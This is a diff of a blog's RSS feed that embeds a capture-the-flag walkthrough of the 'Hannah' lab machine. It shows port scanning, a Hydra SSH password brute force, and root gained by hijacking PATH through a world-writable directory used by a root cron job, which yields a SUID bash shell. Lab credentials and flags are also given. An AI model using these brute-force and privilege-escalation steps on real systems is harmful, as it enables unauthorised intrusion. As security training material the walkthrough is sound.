@@ -1,38 +1,130 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Ssh-Bruteforce on Null Blog</title>
     <link>https://nvru.github.io/tags/ssh-bruteforce/</link>
     <description>Recent content in Ssh-Bruteforce on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Wed, 15 Jul 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/ssh-bruteforce/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Wed, 15 Jul 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/ssh-bruteforce/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Hannah - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/hannah/</link>
       <pubDate>Wed, 15 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/hannah/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.24&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through SSH credential brute forcing, and escalate privileges by abusing an insecure &lt;code&gt;PATH&lt;/code&gt; configuration in a root cron job.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/hannah/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h2 id=&#34;rustscan&#34;&gt;RustScan&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.24 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h2 id=&#34;results&#34;&gt;Results&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT    STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp  open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp  open  http    nginx 1.18.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;113/tcp open  ident
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only three ports were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Hannah machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.24</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through SSH credential brute forcing, and escalate privileges by abusing an insecure <code>PATH</code> configuration in a root cron job.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/hannah/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h2 id="rustscan">RustScan</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.24 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h2 id="results">Results</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT    STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp  open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
+</span></span><span style="display:flex;"><span>80/tcp  open  http    nginx 1.18.0
+</span></span><span style="display:flex;"><span>113/tcp open  ident
+</span></span></code></pre></div><p>Only three ports were exposed:</p>
+<ul>
+<li><strong>22</strong> - SSH</li>
+<li><strong>80</strong> - HTTP (nginx)</li>
+<li><strong>113</strong> - Ident</li>
+</ul>
+<p>SSH immediately became an interesting target because Nmap revealed the username <strong>moksha</strong> as the owner of the HTTP service.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="http">HTTP</h2>
+<p>Browsing to the web server only displayed a simple <strong>&ldquo;Under construction&rdquo;</strong> page.</p>
+<p>There was nothing useful in the page source.</p>
+<p><img alt="Website" loading="lazy" src="/images/hmv/hannah/http.png"></p>
+<hr>
+<h2 id="robotstxt">robots.txt</h2>
+<p>Checking <code>robots.txt</code> revealed an interesting entry.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/enlightenment
+</span></span></code></pre></div><p><img alt="robots" loading="lazy" src="/images/hmv/hannah/robots.png"></p>
+<p>Unfortunately, visiting the directory only resulted in a <strong>404 Not Found</strong> page.</p>
+<p><img alt="404" loading="lazy" src="/images/hmv/hannah/404.png"></p>
+<p>Since nothing useful was available through the website, I continued with further enumeration.</p>
+<hr>
+<h2 id="directory-enumeration">Directory Enumeration</h2>
+<p>Directory brute forcing did not reveal any additional content.</p>
+<p>Because Nmap had already disclosed the username <strong>moksha</strong>, I decided to attempt password brute forcing against SSH instead.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h2 id="ssh-brute-force">SSH Brute Force</h2>
+<p>Using Hydra:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hydra -l moksha -P /opt/wordlists/rockyou-75.txt ssh://10.10.10.24
+</span></span></code></pre></div><p>Hydra successfully recovered the credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: moksha
+</span></span><span style="display:flex;"><span>Password: hannah
+</span></span></code></pre></div><p><img alt="Hydra" loading="lazy" src="/images/hmv/hannah/brute.png"></p>
+<p>Using the recovered credentials, SSH authentication succeeded.</p>
+<p><img alt="SSH Login" loading="lazy" src="/images/hmv/hannah/ssh_moksha.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h2 id="enumeration-1">Enumeration</h2>
+<p>The first thing I checked was whether sudo was installed.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>However, <code>sudo</code> was not installed.</p>
+<p><img alt="sudo" loading="lazy" src="/images/hmv/hannah/sudo.png"></p>
+<p>I also checked whether the system used <strong>doas</strong> instead.</p>
+<p>Unfortunately, it was not available either.</p>
+<p><img alt="doas" loading="lazy" src="/images/hmv/hannah/doas_path.png"></p>
+<p>I continued searching for common privilege escalation vectors.</p>
+<h3 id="opt">/opt</h3>
+<p>Nothing interesting was found.</p>
+<p><img alt="opt" loading="lazy" src="/images/hmv/hannah/opt.png"></p>
+<h3 id="web-directory">Web Directory</h3>
+<p>The web directory also contained nothing useful.</p>
+<p><img alt="web" loading="lazy" src="/images/hmv/hannah/web.png"></p>
+<h3 id="user-cron-jobs">User Cron Jobs</h3>
+<p>The <strong>moksha</strong> user had no cron jobs configured.</p>
+<p><img alt="moksha cron" loading="lazy" src="/images/hmv/hannah/moksha_cron.png"></p>
+<hr>
+<h2 id="root-cron-job">Root Cron Job</h2>
+<p>Checking root&rsquo;s cron jobs revealed something much more interesting.</p>
+<p>Root periodically executed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>touch /tmp/enlIghtenment
+</span></span></code></pre></div><p><img alt="Root Cron" loading="lazy" src="/images/hmv/hannah/root_cron.png"></p>
+<p>While inspecting the environment, I noticed that <code>/media</code> was included in the system <code>PATH</code>.</p>
+<p>Even more importantly, <code>/media</code> was <strong>world writable</strong>, allowing any user to create executable files there.</p>
+<p><img alt="Media Permissions" loading="lazy" src="/images/hmv/hannah/media_perm.png"></p>
+<p>This opened the door for a classic <strong>PATH hijacking</strong> attack.</p>
+<hr>
+<h2 id="path-hijacking">PATH Hijacking</h2>
+<p>I created a malicious executable named <code>touch</code> inside <code>/media</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/env bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>cp /bin/bash /tmp/shell
+</span></span><span style="display:flex;"><span>chmod u+s /tmp/shell
+</span></span></code></pre></div><p>After creating the file, I made it executable.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">777</span> /media/touch
+</span></span></code></pre></div><blockquote>
+<p>The <code>777</code> permissions are excessive but acceptable for this CTF demonstration.</p>
+</blockquote>
+<p>To monitor the attack, I watched the <code>/tmp</code> directory.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>watch ls -la /tmp/
+</span></span></code></pre></div><p>Eventually, the root cron job executed my malicious <code>touch</code> binary instead of the legitimate system binary.</p>
+<p>A SUID bash shell was created.</p>
+<p>Running:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/tmp/shell -p
+</span></span></code></pre></div><p>provided a root shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hmv/hannah/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>moksha:hannah
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMVGGHFWP2023
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMVHAPPYNY2023
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
